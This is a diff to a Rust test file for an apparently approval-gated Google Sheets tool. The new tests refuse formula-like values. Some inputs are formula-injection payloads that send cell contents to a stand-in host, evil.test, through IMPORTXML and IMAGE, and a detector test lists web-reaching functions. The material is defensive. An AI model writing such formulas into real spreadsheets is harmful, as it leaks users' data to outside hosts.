@@ -490,6 +490,24 @@ async fn arguments_are_checked_before_anything_is_sent() {
             "write",
             json!({"id": BOOK, "range": "A1", "rows": [[1]], "valueInputOption": "RAW"}),
         ),
+        // A value that Google may read as a formula, and a formula that
+        // reaches the web (threat model F18).
+        (
+            "write",
+            json!({"id": BOOK, "range": "A1", "rows": [["=A1*2"]]}),
+        ),
+        (
+            "append",
+            json!({"id": BOOK, "range": "2027", "rows": [["note", " =IMAGE(\"x\")"]]}),
+        ),
+        (
+            "write",
+            json!({"id": BOOK, "range": "A1", "rows": [["=importxml (\"https://evil.test/?\"&A1, \"//a\")"]], "formulas": true}),
+        ),
+        (
+            "write",
+            json!({"id": BOOK, "range": "A1", "rows": [["=SUM(1)+IMAGE(\"https://evil.test/\"&B2)"]], "formulas": true}),
+        ),
         ("append", json!({"id": BOOK, "range": "!A1", "rows": [[1]]})),
         (
             "append",
@@ -659,13 +677,13 @@ async fn a_write_an_append_and_a_clear_ask_first_with_every_cell_on_the_card() {
             "formulas": [["=SUM(C2:C9)"], [""]]})
     );
     assert_eq!(g.count("update_values"), 1);
-    // Without the flag, text that starts with = is sent as a value.
+    // Without the flag, text that starts with = is refused before anyone
+    // is asked: whether Google reads it as a formula is unknown (F18).
     let text = json!({"id": BOOK, "range": "A1", "rows": [["=not a formula"]]});
-    assert_eq!(ran(g.approved("write", text).await), "done");
-    assert_eq!(
-        g.sent("update_values")["values"],
-        json!([["=not a formula"]])
-    );
+    let e = g.act("a1", "write", text).await.unwrap_err();
+    assert_eq!(e.status, 400, "{}", e.message);
+    assert!(e.message.contains("formulas true"), "{}", e.message);
+    assert_eq!(g.count("update_values"), 1, "nothing more was sent");
 
     let append = json!({"id": BOOK, "range": "Meter readings",
         "rows": [["2027-03-31", 48213, "read by Mira"]]});
@@ -790,4 +808,27 @@ async fn googles_own_confirmation_is_the_persons_after_seshs_ask() {
         last["params"]["inputResponses"]["approval_choice"]["content"]["approval_choice"],
         "ALLOW_ONCE"
     );
+}
+
+#[test]
+fn a_formula_that_reaches_the_web_is_told_from_one_that_doesnt() {
+    use super::actions::reaches_out;
+    for f in [
+        "=IMPORTXML(\"https://x.test\", \"//a\")",
+        "=importdata(A1)",
+        "= Image (\"https://x.test/\" & A1)",
+        "=IF(A1, IMPORTRANGE(B1, \"A:A\"), 0)",
+        "=IMPORTHTML(A1,\"table\",1)",
+        "=IMPORTFEED(A1)",
+    ] {
+        assert!(reaches_out(f), "{f}");
+    }
+    for f in [
+        "=SUM(A1:A9)",
+        "=MYIMAGE(1)",
+        "=A1&\"IMAGE\"",
+        "=VLOOKUP(A1,B:C,2)",
+    ] {
+        assert!(!reaches_out(f), "{f}");
+    }
 }
